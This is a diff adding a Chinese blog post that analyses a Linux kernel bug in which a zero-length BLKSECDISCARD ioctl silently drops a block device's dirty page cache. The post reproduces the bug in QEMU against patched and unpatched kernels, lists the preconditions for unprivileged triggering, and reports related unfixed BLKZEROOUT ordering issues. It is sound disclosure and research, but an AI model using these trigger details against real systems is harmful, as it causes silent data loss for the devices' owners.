@@ -32,6 +32,242 @@
       </tags>
   </entry>
   <entry>
+    <title>BLKSECDISCARD(0,0) 清空整盘页缓存：CVE-2026-143665 补丁逆推、双内核 QEMU 实测与 4Kn 残留</title>
+    <url>/2026/12/24/blksecdiscard-zero-length-pagecache-cve-2026-143665-4kn/</url>
+    <content><![CDATA[<h2 id="blksecdiscard00-清空整盘页缓存cve-2026-143665-补丁逆推-双内核-qemu-实测与-4kn-残留"><a class="anchor" href="#blksecdiscard00-清空整盘页缓存cve-2026-143665-补丁逆推-双内核-qemu-实测与-4kn-残留">#</a> BLKSECDISCARD (0,0) 清空整盘页缓存：CVE-2026-143665 补丁逆推、双内核 QEMU 实测与 4Kn 残留</h2>
+<p>12 月 7 日公开的 CVE-2026-143665 读起来像段子： <code>BLKSECDISCARD</code>  传  <code>&#123;0, 0&#125;</code> ， <code>end = start + len</code>  得 0， <code>end - 1</code>  在 uint64 里回绕成  <code>0xFFFFFFFFFFFFFFFF</code> ，传到  <code>truncate_bdev_range()</code>  正好是「截到文件尾」的哨兵  <code>-1</code> 。一次 0 字节的「安全擦除」，把整块块设备的页缓存删光，ioctl 还返回 0。上游 11 月 2 日的提交  <code>aea1c2ec03b3</code>  用  <code>blk_validate_byte_range()</code>  替掉了手写校验，6.12.121 起带上修复。</p>
+<p>公开的 PoC 仓库已经在 Ubuntu 的 7.3 内核上把这条链走过：自造一个  <code>seblk</code>  块驱动、QEMU 起内核、脏页  <code>0x42</code>  变回磁盘的  <code>0x41</code> 。我把这套骨架搬回来，对着手边这台 Debian 13（6.12.115）重跑，又从 trixie-security 拉了修复版 6.12.122 的  <code>vmlinuz</code>  和内核头做对照，还给驱动加了个  <code>lbs</code>  参数（逻辑块大小 512 / 4096），想看看把这台设备「换成 4K 扇区」会怎样。四轮跑完，除了复现，还量到三件公开 WRITEUP 里没写的：4Kn 上一条被  <code>EINVAL</code>  拒绝掉的  <code>BLKSECDISCARD</code>  其实已经动过页缓存； <code>EPERM</code>  之前 truncate 早已跑完的情况在 6.12.122 依然存在；最后一条落在隔壁的  <code>BLKZEROOUT</code>  身上 ——6.12.122 和主线 master 里它都还是「先截断、后校验」。</p>
+<a id="more"></a>
+<h2 id="一-13-行补丁uint64_t-end-和-loff_t-lend"><a class="anchor" href="#一-13-行补丁uint64_t-end-和-loff_t-lend">#</a> 一、13 行补丁： <code>uint64_t end</code>  和  <code>loff_t lend</code></h2>
+<p>先把 6.12 代  <code>block/ioctl.c</code>  里的原样函数摆出来：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">int</span> <span class="title">blk_ioctl_secure_erase</span><span class="params">(struct block_device *bdev, <span class="keyword">blk_mode_t</span> mode,</span></span></span><br><span class="line"><span class="function"><span class="params">		<span class="keyword">void</span> __user *argp)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">	<span class="keyword">uint64_t</span> start, len, end;</span><br><span class="line">	<span class="keyword">uint64_t</span> range[<span class="number">2</span>];</span><br><span class="line">	<span class="keyword">int</span> err;</span><br><span class="line"></span><br><span class="line">	<span class="keyword">if</span> (!(mode &amp; BLK_OPEN_WRITE))</span><br><span class="line">		<span class="keyword">return</span> -EBADF;</span><br><span class="line">	<span class="keyword">if</span> (!bdev_max_secure_erase_sectors(bdev))</span><br><span class="line">		<span class="keyword">return</span> -EOPNOTSUPP;</span><br><span class="line">	<span class="keyword">if</span> (copy_from_user(range, argp, <span class="keyword">sizeof</span>(range)))</span><br><span class="line">		<span class="keyword">return</span> -EFAULT;</span><br><span class="line"></span><br><span class="line">	start = range[<span class="number">0</span>];</span><br><span class="line">	len = range[<span class="number">1</span>];</span><br><span class="line">	<span class="keyword">if</span> ((start &amp; <span class="number">511</span>) || (len &amp; <span class="number">511</span>))</span><br><span class="line">		<span class="keyword">return</span> -EINVAL;</span><br><span class="line">	<span class="keyword">if</span> (check_add_overflow(start, len, &amp;end) ||</span><br><span class="line">	    end &gt; bdev_nr_bytes(bdev))</span><br><span class="line">		<span class="keyword">return</span> -EINVAL;</span><br><span class="line"></span><br><span class="line">	filemap_invalidate_lock(bdev-&gt;bd_mapping);</span><br><span class="line">	err = truncate_bdev_range(bdev, mode, start, end - <span class="number">1</span>);</span><br><span class="line">	<span class="keyword">if</span> (!err)</span><br><span class="line">		err = blkdev_issue_secure_erase(bdev, start &gt;&gt; <span class="number">9</span>, len &gt;&gt; <span class="number">9</span>,</span><br><span class="line">						GFP_KERNEL);</span><br><span class="line">	filemap_invalidate_unlock(bdev-&gt;bd_mapping);</span><br><span class="line">	<span class="keyword">return</span> err;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>truncate_bdev_range()</code>  的第四个参数是  <code>loff_t lend</code> （inclusive）。 <code>lend == -1</code>  这个值不是碰巧的： <code>truncate_inode_pages_range()</code>  里专门给它留了注释。</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">start = (lstart + PAGE_SIZE - <span class="number">1</span>) &gt;&gt; PAGE_SHIFT;</span><br><span class="line"><span class="keyword">if</span> (lend == <span class="number">-1</span>)</span><br><span class="line">	<span class="comment">/*</span></span><br><span class="line"><span class="comment">	 * lend == -1 indicates end-of-file so we have to set &#x27;end&#x27;</span></span><br><span class="line"><span class="comment">	 * to the highest possible pgoff_t and since the type is</span></span><br><span class="line"><span class="comment">	 * unsigned we&#x27;re using -1.</span></span><br><span class="line"><span class="comment">	 */</span></span><br><span class="line">	end = <span class="number">-1</span>;</span><br><span class="line"><span class="keyword">else</span></span><br><span class="line">	end = (lend + <span class="number">1</span>) &gt;&gt; PAGE_SHIFT;</span><br></pre></td></tr></table></figure>
+<p><code>start = 0, len = 0</code>  时， <code>end = 0</code> ， <code>end - 1</code>  从 uint64 的 0 减出  <code>0xFFFFFFFFFFFFFFFF</code> ，按  <code>loff_t</code>  读就是  <code>-1</code> ，恰好命中「全删到文件尾」。删完之后， <code>blkdev_issue_secure_erase(bdev, 0, 0)</code>  的  <code>while (nr_sects)</code>  执行 0 次 —— 什么都没擦，返回 0。所以调用方看见的成功返回值，和页缓存里发生的事，是两码事。</p>
+<p>修复长这样（上游  <code>aea1c2ec03b3</code> ， <code>block/ioctl.c</code>  净改 5 增 8 删）：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-	uint64_t start, len, end;</span></span><br><span class="line"><span class="deletion">-	uint64_t range[2];</span></span><br><span class="line"><span class="addition">+	uint64_t range[2], start, len;</span></span><br><span class="line">...</span><br><span class="line"><span class="deletion">-	if ((start &amp; 511) || (len &amp; 511))</span></span><br><span class="line"><span class="deletion">-		return -EINVAL;</span></span><br><span class="line"><span class="deletion">-	if (check_add_overflow(start, len, &amp;end) ||</span></span><br><span class="line"><span class="deletion">-	    end &gt; bdev_nr_bytes(bdev))</span></span><br><span class="line"><span class="deletion">-		return -EINVAL;</span></span><br><span class="line"><span class="addition">+	err = blk_validate_byte_range(bdev, start, len);</span></span><br><span class="line"><span class="addition">+	if (err)</span></span><br><span class="line"><span class="addition">+		return err;</span></span><br><span class="line">...</span><br><span class="line"><span class="deletion">-	err = truncate_bdev_range(bdev, mode, start, end - 1);</span></span><br><span class="line"><span class="addition">+	err = truncate_bdev_range(bdev, mode, start, start + len - 1);</span></span><br></pre></td></tr></table></figure>
+<p><code>blk_validate_byte_range()</code>  就在同一个文件里（BLKDISCARD 走的就是它），把「零长度」和「对齐」一起管了：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">int</span> <span class="title">blk_validate_byte_range</span><span class="params">(struct block_device *bdev,</span></span></span><br><span class="line"><span class="function"><span class="params">				   <span class="keyword">uint64_t</span> start, <span class="keyword">uint64_t</span> len)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">	<span class="keyword">unsigned</span> <span class="keyword">int</span> bs_mask = bdev_logical_block_size(bdev) - <span class="number">1</span>;</span><br><span class="line">	<span class="keyword">uint64_t</span> end;</span><br><span class="line"></span><br><span class="line">	<span class="keyword">if</span> ((start | len) &amp; bs_mask)</span><br><span class="line">		<span class="keyword">return</span> -EINVAL;</span><br><span class="line">	<span class="keyword">if</span> (!len)</span><br><span class="line">		<span class="keyword">return</span> -EINVAL;</span><br><span class="line">	<span class="keyword">if</span> (check_add_overflow(start, len, &amp;end) || end &gt; bdev_nr_bytes(bdev))</span><br><span class="line">		<span class="keyword">return</span> -EINVAL;</span><br><span class="line"></span><br><span class="line">	<span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>补丁 message 里有句话很诚实： <code>check_add_overflow()</code>  是上一个补丁  <code>697ba0b6ec4a</code>  为了修  <code>start + len</code>  溢出加的，但那个补丁没管  <code>start=0, len=0</code> 。顺手动的一笔是把对齐检查从硬编码 512 换成  <code>bdev_logical_block_size()</code> —— 这一句在后面 4Kn 那节会变成一件独立的事。</p>
+<h2 id="二-为什么偏偏只有-start0-才炸"><a class="anchor" href="#二-为什么偏偏只有-start0-才炸">#</a> 二、为什么偏偏只有  <code>start=0</code>  才炸</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152366337-a151r-fig1_zero_arithmetic.png?v=2" alt="CVE-2026-143665 调用链：start=0,len=0 时 end-1 回绕成 UINT64_MAX，truncate_inode_pages_range 收到 lend=-1 哨兵把整块设备的页缓存删光，后半段循环 0 次返回 0" /></p>
+<p><code>lend = end - 1 = start + len - 1</code> ，把三种  <code>len=0</code>  排开：</p>
+<ul>
+<li><code>start = 0</code> ： <code>lend = UINT64_MAX → -1</code>  → 整盘删；</li>
+<li><code>start &gt; 0</code> ： <code>lend = start - 1 &lt; lstart</code>  → 空区间，什么都不干；</li>
+<li><code>start = size</code> ：同上，空区间。</li>
+</ul>
+<p>我一开始猜  <code>len=0</code>  是「从 start 擦到文件尾」，于是照着 8 MiB 的偏移做了一轮 —— 结果  <code>c2048</code>  纹丝不动。回头对着  <code>mm/truncate.c</code>  一行行算才发现  <code>end - 1</code>  是  <code>start - 1</code> 。这个否证反倒给「只有 start=0 危险」补了个实测注脚：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">C_PRE  c100=42 c2048=42 c3000=42</span><br><span class="line">C_IOCTL rc=0</span><br><span class="line">C_POST c100=42 c2048=42 c3000=42</span><br><span class="line"></span><br><span class="line">C2_PRE  p10[0]=42 p10[1023]=42 p11=42</span><br><span class="line">C2_IOCTL rc=0</span><br><span class="line">C2_POST p10[0]=42 p10[511]=42 p10[512]=42 p11=42</span><br></pre></td></tr></table></figure>
+<p>两轮「 <code>len=0</code> 、 <code>start</code>  非零」的请求都返回 0，页缓存一个字节没动。也就是说这个洞的触发面非常窄：只有  <code>&#123;0, 0&#125;</code>  一条。窄归窄，它换来的效果是整块设备的页缓存（脏页也算）一次性清零，而且不需要任何特权（下一节实测）。</p>
+<h2 id="三-四轮实测造一块会安全擦除的盘再拿两个内核去撞"><a class="anchor" href="#三-四轮实测造一块会安全擦除的盘再拿两个内核去撞">#</a> 三、四轮实测：造一块「会安全擦除」的盘，再拿两个内核去撞</h2>
+<p>本机  <code>vda</code>  的  <code>discard_max_bytes</code>  是 0，sysfs 里连 secure-erase 属性都没有，而  <code>blk_ioctl_secure_erase()</code>  的第一道门就是  <code>bdev_max_secure_erase_sectors(bdev) != 0</code> （不是的话直接  <code>EOPNOTSUPP</code> ）。于是拿公开 PoC 里的  <code>seblk</code>  骨架：一个最小 blk-mq 驱动， <code>vzalloc</code>  32 MiB 内存盘，队列上限里写  <code>max_secure_erase_sectors = 1024</code> ， <code>REQ_OP_SECURE_ERASE</code>  落到  <code>memset</code> 。我加了两件事： <code>se_mb</code>  和  <code>lbs</code>  两个模块参数（默认 512），以及让所有读写走真实页缓存语义的探针。</p>
+<p>对照的内核来自 Debian 的 trixie-security 仓：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">mkdir -p fixed/debs &amp;&amp; <span class="built_in">cd</span> fixed/debs</span><br><span class="line">apt-get -o Dir::Etc::sourcelist=./debian.list \</span><br><span class="line">        -o Dir::Etc::sourceparts=- download \</span><br><span class="line">    linux-image-6.12.122+deb13-amd64 linux-headers-6.12.122+deb13-amd64 \</span><br><span class="line">    linux-headers-6.12.122+deb13-common linux-kbuild-6.12.122+deb13</span><br><span class="line"><span class="keyword">for</span> d <span class="keyword">in</span> *.deb; <span class="keyword">do</span> dpkg-deb -x <span class="string">&quot;<span class="variable">$d</span>&quot;</span> ../sysroot/; <span class="keyword">done</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 6.12.115 用宿主的头；6.12.122 用解出来的头，两个 ko 各编一份</span></span><br><span class="line">make -C /lib/modules/6.12.115+deb13.1-amd64/build M=<span class="variable">$PWD</span> modules</span><br><span class="line">make -C ../sysroot/usr/src/linux-headers-6.12.122+deb13-amd64 M=<span class="variable">$PWD</span> modules</span><br></pre></td></tr></table></figure>
+<p>每轮把同一个静态  <code>/init</code> 、同一个  <code>seblk.ko</code>  塞进 initramfs，用 QEMU（TCG，无 KVM）起对应的  <code>vmlinuz</code> ， <code>-append</code>  里只差一个  <code>seblk.lbs=512|4096</code> ：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">gcc -static -O2 -o initramfs/init probe.c</span><br><span class="line">(<span class="built_in">cd</span> initramfs &amp;&amp; find . -print0 | cpio --null -o -H newc | gzip -1) &gt; initrd.gz</span><br><span class="line">qemu-system-x86_64 -m 768 -smp 2 -kernel vmlinuz-x.y.z -initrd initrd.gz \</span><br><span class="line">  -append <span class="string">&quot;console=ttyS0 panic=-1 quiet seblk.lbs=4096&quot;</span> \</span><br><span class="line">  -nographic -no-reboot -accel tcg,thread=multi</span><br></pre></td></tr></table></figure>
+<p>探针开机后先  <code>echo 0 &gt; dirty_writeback_centisecs</code> （不然脏页会被后台回写洗掉），再对每个测试点：写 seed  <code>0x41</code>  并  <code>fsync</code> ，buffered write  <code>0x42</code> （脏页），必要时  <code>mincore()</code>  看页面驻留位图，发 ioctl，读回来对比。四轮（6.12.115 / 6.12.122 × lbs=512 / 4096）每轮 build + 开机 + 跑完大约 8 秒。最核心的两条输出：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"># 6.12.115 · lbs=512 · B: BLKSECDISCARD &#123;0,0&#125;</span><br><span class="line">B_PRE cache0=42 cache1=43 (seed 41/40, no fsync)</span><br><span class="line">B_RES_PRE 110</span><br><span class="line">B_IOCTL rc=0</span><br><span class="line">B_RES_POST 000</span><br><span class="line">B_POST cache0=41 cache1=40</span><br><span class="line"></span><br><span class="line"># 6.12.122 · lbs=512 · 同一个 B</span><br><span class="line">B_RES_PRE 110</span><br><span class="line">B_IOCTL rc=-22</span><br><span class="line">B_RES_POST 110</span><br><span class="line">B_POST cache0=42 cache1=43</span><br></pre></td></tr></table></figure>
+<p><code>B_RES</code>  是  <code>mincore()</code>  对三个页的驻留位图。 <code>110 → 000</code>  这一步没有歧义：页不是「被改写了」，是「从页缓存里消失了」，下一次 buffered 读重新从设备读回来，于是看到 seed 的  <code>0x41</code> 。修好的内核上，同一个请求连门都没进（ <code>-22</code> ），驻留位图原样  <code>110</code> 。</p>
+<p>12 个测试点 × 4 个配置的完整矩阵画在下面这张图里。红底 = 调用方拿到错误（或成功）但脏页早就没了的格子；绿 = 任何缓存变化之前就被拦下。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152374270-81p30-fig3_measured_matrix.png?v=2" alt="四轮实测矩阵：6.12.115 与 6.12.122 两个内核 × lbs=512/4096 两种设备，各测试点返回值与脏页是否被丢弃" /></p>
+<p>图里还有几行值得单拎出来： <code>G</code>  是 uid 65534（ <code>chmod 0666</code>  之后的  <code>/dev/seblk0</code> ， <code>setuid(65534)</code>  的子进程）拿到  <code>rc=0</code> ，脏页照样掉 —— 这条 ioctl 路径上没有  <code>CAP_SYS_ADMIN</code> ； <code>H</code>  是拿第二把  <code>O_RDWR|O_EXCL</code>  的 fd 占住设备后，共享 fd 的请求落进  <code>bd_prepare_to_claim()</code>  的失败分支，走  <code>invalidate_inode_pages2_range()</code> ，脏页在，返回  <code>EBUSY</code> （16）；换成自己  <code>O_EXCL</code>  打开的那把 fd 发同一个请求 →  <code>rc=0</code> ，页没了。也就是说「挂载着文件系统」或者「有人占着」确实能挡住整盘那一版，挡法还很粗暴。</p>
+<h2 id="四-三个公开-writeup-没写的观测"><a class="anchor" href="#四-三个公开-writeup-没写的观测">#</a> 四、三个公开 WRITEUP 没写的观测</h2>
+<h3 id="41-4kneinval-是在页缓存被动过之后才返回的"><a class="anchor" href="#41-4kneinval-是在页缓存被动过之后才返回的">#</a> 4.1 4Kn： <code>EINVAL</code>  是在页缓存被动过之后才返回的</h3>
+<p>把设备逻辑块大小设成 4096，发一条  <code>BLKSECDISCARD(512, 8192)</code> 。512 是 512 的倍数，前两道校验全过（老代码的  <code>&amp; 511</code>  是硬编码，不看实际块大小），于是  <code>truncate_bdev_range(bdev, mode, 512, 8703)</code>  先跑：</p>
+<ul>
+<li>页 1（4096–8191，整页在区间内）被删掉，回落到设备上的 seed  <code>0x41</code> ；</li>
+<li>页 0 的 512–4095、页 2 的 0–511 落在区间两端， <code>truncate_inode_partial_folio()</code>  把这两段清零，页面本身留着；</li>
+<li>然后才轮到  <code>blkdev_issue_secure_erase(bdev, 1, 16)</code> ： <code>bs_mask = (4096 &gt;&gt; 9) - 1 = 7</code> ， <code>(sector | nr_sects) &amp; bs_mask</code>  =  <code>(1 | 16) &amp; 7</code>  = 1 ≠ 0 →  <code>-EINVAL</code> 。</li>
+</ul>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">K_PRE  p0[0]=42 p0[256]=42 p0[511]=42 p0[512]=42 p1=42 p2[0]=42 p2[1023]=42 p2[1024]=42</span><br><span class="line">K_IOCTL rc=-22</span><br><span class="line">K_POST p0[0]=42 p0[256]=42 p0[511]=42 p0[512]=00 p1=41 p2[0]=00 p2[1023]=42 p2[1024]=42</span><br></pre></td></tr></table></figure>
+<p>6.12.122 同一请求： <code>K_IOCTL rc=-22</code> ， <code>K_POST</code>  八个采样点全是  <code>42</code> ，一个没动。空口无凭，采样点画成页图看更直观：</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152378097-zddrs-fig4_4kn_pagemap.png?v=2" alt="4Kn 上 BLKSECDISCARD(512,8192) 返回 EINVAL 但页 1 已被丢、页 0/页 2 被部分清零；修复内核同请求无副作用；BLKZEROOUT 在修复内核上仍会动缓存" /></p>
+<p>为什么要单说这一条：调用方的 return code 是  <code>-EINVAL</code> 。按常识，被拒绝的请求等于什么都没发生 —— 审计日志里也是这条失败；可脏页已经被削掉了。严格来说这不算「同一条 bug」，它是同一个函数里「先动手、后校验」的顺序问题：老代码的对齐检查只认 512，补丁换成  <code>bdev_logical_block_size()</code>  之后才把这条路也堵上。谁在 4Kn 盘上发了一个没对齐到 4096 的  <code>BLKSECDISCARD</code> ，都会被它顺手带走一截缓存。</p>
+<h3 id="42-只读设备eperm-之前-truncate-早就跑完了修完还在"><a class="anchor" href="#42-只读设备eperm-之前-truncate-早就跑完了修完还在">#</a> 4.2 只读设备： <code>EPERM</code>  之前 truncate 早就跑完了（修完还在）</h3>
+<p>同文件里的  <code>blk_ioctl_discard()</code>  有两道前置检查：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (!(mode &amp; BLK_OPEN_WRITE))</span><br><span class="line">	<span class="keyword">return</span> -EBADF;</span><br><span class="line"><span class="keyword">if</span> (bdev_read_only(bdev))</span><br><span class="line">	<span class="keyword">return</span> -EPERM;</span><br><span class="line">err = blk_validate_byte_range(bdev, start, len);</span><br></pre></td></tr></table></figure>
+<p><code>blk_ioctl_secure_erase()</code>  少了中间那条（ <code>bdev_read_only</code>  只出现在更下面的  <code>blkdev_issue_secure_erase()</code>  里，也就是 truncate 之后）。拿  <code>BLKROSET=1</code>  把设备设成只读再测：</p>
+<table>
+<thead>
+<tr>
+<th>配置</th>
+<th>请求</th>
+<th>返回</th>
+<th>页内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>6.12.115</td>
+<td><code>&#123;0,0&#125;</code></td>
+<td><code>EPERM(1)</code></td>
+<td><code>0x42 → 0x41</code> （掉了）</td>
+</tr>
+<tr>
+<td>6.12.122</td>
+<td><code>&#123;0,0&#125;</code></td>
+<td><code>EINVAL(22)</code></td>
+<td><code>0x42</code>  保留</td>
+</tr>
+<tr>
+<td>6.12.122</td>
+<td><code>&#123;0,4096&#125;</code>  合法区间</td>
+<td><code>EPERM(1)</code></td>
+<td><code>0x42 → 0x41</code> （掉了）</td>
+</tr>
+<tr>
+<td>6.12.122</td>
+<td><code>BLKDISCARD &#123;0,4096&#125;</code></td>
+<td><code>EPERM(1)</code></td>
+<td><code>0x42</code>  保留</td>
+</tr>
+</tbody>
+</table>
+<p>后两行的对比是重点： <code>BLKDISCARD</code>  在  <code>truncate</code>  之前就返回  <code>EPERM</code> ，页没事； <code>BLKSECDISCARD</code>  的合法区间在修好的 6.12.122 上依然是「truncate 跑完 →  <code>blkdev_issue_secure_erase</code>  的  <code>bdev_read_only</code>  检查 →  <code>EPERM</code> 」。要让这个可观测，得先在只读之前留下脏页（比如  <code>BLKROSET</code>  之前写过缓冲 IO），算是边角场景 —— 但它跟 4.1 是同一个根源：<strong>把「可能让数据消失的 truncate」放在所有校验的最后面</strong>。</p>
+<h3 id="43-补丁只管了-blksecdiscardblkzeroout-还是先截断-后校验"><a class="anchor" href="#43-补丁只管了-blksecdiscardblkzeroout-还是先截断-后校验">#</a> 4.3 补丁只管了  <code>BLKSECDISCARD</code> ： <code>BLKZEROOUT</code>  还是「先截断、后校验」</h3>
+<p>这一点是四轮跑完看矩阵才注意到的：同一台 4Kn 设备、同样是  <code>(512, 8192)</code> ，换成  <code>BLKZEROOUT</code> ，<strong>在修好的 6.12.122 上</strong>依然返回  <code>-22</code>  而缓存已经被改过：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">M_IOCTL_ZEROOUT rc=-1 errno=22</span><br><span class="line"># 6.12.122 · lbs=4096</span><br><span class="line">M_POST p0[0]=42 p0[512]=00 p1=41 p2[0]=00 p2[1024]=42</span><br></pre></td></tr></table></figure>
+<p>对着源码就明白了， <code>blk_ioctl_zeroout()</code>  到现在还是自己写死的 512 校验：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">start = range[<span class="number">0</span>];</span><br><span class="line">len = range[<span class="number">1</span>];</span><br><span class="line">end = start + len - <span class="number">1</span>;</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (start &amp; <span class="number">511</span>)</span><br><span class="line">	<span class="keyword">return</span> -EINVAL;</span><br><span class="line"><span class="keyword">if</span> (len &amp; <span class="number">511</span>)</span><br><span class="line">	<span class="keyword">return</span> -EINVAL;</span><br><span class="line"><span class="keyword">if</span> (end &gt;= (<span class="keyword">uint64_t</span>)bdev_nr_bytes(bdev))</span><br><span class="line">	<span class="keyword">return</span> -EINVAL;</span><br><span class="line"><span class="keyword">if</span> (end &lt; start)</span><br><span class="line">	<span class="keyword">return</span> -EINVAL;</span><br><span class="line"></span><br><span class="line"><span class="comment">/* Invalidate the page cache, including dirty pages */</span></span><br><span class="line">filemap_invalidate_lock(bdev-&gt;bd_mapping);</span><br><span class="line">err = truncate_bdev_range(bdev, mode, start, end);</span><br><span class="line">...</span><br><span class="line">err = blkdev_issue_zeroout(bdev, start &gt;&gt; <span class="number">9</span>, len &gt;&gt; <span class="number">9</span>, ...);</span><br></pre></td></tr></table></figure>
+<p>它靠  <code>end &lt; start</code>  拒掉了  <code>len=0</code> （ <code>start + 0 - 1 = start - 1</code> ），但 4Kn 的错位请求照样过得了 512 这一关， <code>truncate</code>  先跑，然后在  <code>blkdev_issue_zeroout()</code>  的  <code>(sector | nr_sects) &amp; bs_mask</code>  才  <code>EINVAL</code> 。另外它也没有  <code>bdev_read_only</code>  预检 —— <code>BLKROSET=1</code>  之后  <code>BLKZEROOUT(0, 8192)</code>  四轮全是  <code>EPERM</code>  伴随  <code>c1=41</code> （页  <code>0x42→0x41</code> ），修前修后一个样。</p>
+<p>我顺手把  <code>torvalds/linux</code>  当下 master 的  <code>block/ioctl.c</code>  拉下来看了一眼： <code>blk_ioctl_zeroout()</code>  依旧写死  <code>if (start &amp; 511)</code> ， <code>truncate_bdev_range()</code>  依旧在  <code>blkdev_issue_zeroout()</code>  前面；而  <code>blk_ioctl_secure_erase()</code>  已经换成了  <code>blk_validate_byte_range()</code> 。修的是点，不是面。最省事的补法就是把 zeroout 也拽回共用校验：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">int</span> <span class="title">blk_ioctl_zeroout</span><span class="params">(struct block_device *bdev, <span class="keyword">blk_mode_t</span> mode,</span></span></span><br><span class="line"><span class="function"><span class="params">			     <span class="keyword">unsigned</span> <span class="keyword">long</span> arg)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">	...</span><br><span class="line">	<span class="keyword">if</span> (bdev_read_only(bdev))          <span class="comment">/* 对齐 blk_ioctl_discard 的前置检查 */</span></span><br><span class="line">		<span class="keyword">return</span> -EPERM;</span><br><span class="line">	err = blk_validate_byte_range(bdev, start, len);</span><br><span class="line">	<span class="keyword">if</span> (err)</span><br><span class="line">		<span class="keyword">return</span> err;</span><br><span class="line">	...</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152370366-9uid5-fig2_guard_matrix.png?v=2" alt="四个 ioctl 路径的校验差异：BLKDISCARD/BLKZEROOUT/BLKSECDISCARD 在只读预检、零长度拒绝、对齐粒度、truncate 时机上的对照矩阵" /></p>
+<p>:::note info 这是观察，不是新的 CVE<br />
+ 上面 zeroout 两条（4Kn 错位 + 只读）是本次实测的结果，我们只核到 6.12.122 的二进制行为与当下 master 的源码文本，没有在 master 上开机重跑，也没有去申 CVE。按 4.1 的同一套判据看，它和已修的  <code>BLKSECDISCARD</code>  是同族问题。<br />
+:::</p>
+<h2 id="五-谁能用上这把钥匙前置条件清单"><a class="anchor" href="#五-谁能用上这把钥匙前置条件清单">#</a> 五、谁能用上这把钥匙：前置条件清单</h2>
+<p>把 CVE 的 5 条前置条件按本次实测逐条标上状态：</p>
+<table>
+<thead>
+<tr>
+<th>条件</th>
+<th>说明</th>
+<th>本次实测</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>有洞的内核</td>
+<td>从  <code>0bd1ed4860d0</code>  起，修在 6.1.195 / 6.6.165 / 6.12.121 / 6.18.67</td>
+<td>6.12.115 中招，6.12.122 不中</td>
+</tr>
+<tr>
+<td>设备支持 secure erase</td>
+<td><code>max_secure_erase_sectors &gt; 0</code> ，纯 discard 不够，会在第一道门  <code>EOPNOTSUPP</code></td>
+<td>自造设备 1024 扇区</td>
+</tr>
+<tr>
+<td>能  <code>O_RDWR</code>  打开</td>
+<td>只有 DAC 权限，没有  <code>CAP_SYS_ADMIN</code>  检查</td>
+<td>uid 65534  <code>rc=0</code></td>
+</tr>
+<tr>
+<td>没被独占持有</td>
+<td>未挂载，或者自己  <code>O_EXCL</code>  打开；有 fs 挂载会走  <code>invalidate_inode_pages2_range()</code></td>
+<td>共享 fd 得  <code>EBUSY</code> ； <code>O_EXCL</code>  得  <code>rc=0</code></td>
+</tr>
+<tr>
+<td>有脏页</td>
+<td>全是干净页时只有「下一次读要回盘」的性能损失</td>
+<td>mincore  <code>110→000</code></td>
+</tr>
+</tbody>
+</table>
+<p>说实话，最后一条最难凑：这台设备的页缓存里得有还没落盘的东西。能碰到的场景一般是「未挂载但被直接用」的裸设备 —— 容器  <code>--device</code>  透进去的盘、 <code>iscsi</code>  /  <code>ceph rbd</code>  的 LUN、数据库自己管的 raw 分区、镜像服务的裸盘。挂载着的文件系统反而不怕： <code>bd_prepare_to_claim()</code>  失败后走的那条  <code>invalidate_inode_pages2_range()</code>  遇到脏页会回  <code>-EBUSY</code> （我们 H 那行  <code>EBUSY</code>  就是在模拟这件事），数据还在。这也解释了各家评分为什么吵成一团：SUSE 给 5.5、CVSS v4 算 6.8、Amazon Linux 只给 3.3、Tenable 给 5.9—— 纯本地、要设备写权限、还要正好有脏页。</p>
+<h2 id="六-时间线-复现命令和没做的事"><a class="anchor" href="#六-时间线-复现命令和没做的事">#</a> 六、时间线、复现命令和没做的事</h2>
+<ul>
+<li>11-02：上游提交  <code>aea1c2ec03b3</code> （Zizhi Wo，Reviewed-by 里有 Christoph Hellwig / Bart Van Assche）。</li>
+<li>12-03：CVE 预留；12-07：CVE 公开发布（ <code>CVE_RECORD</code>  的  <code>datePublished</code> ）。</li>
+<li>12 月中旬：Debian 的  <code>linux-image-6.12.122+deb13-amd64</code> （版本 6.12.122-1）进 trixie-security；在此之前 13.1 是 6.12.115。</li>
+<li>12-25：本文这套四轮 QEMU 对照。</li>
+</ul>
+<p>复现的最小命令集就是第三、四节里的那些，归纳成三步：</p>
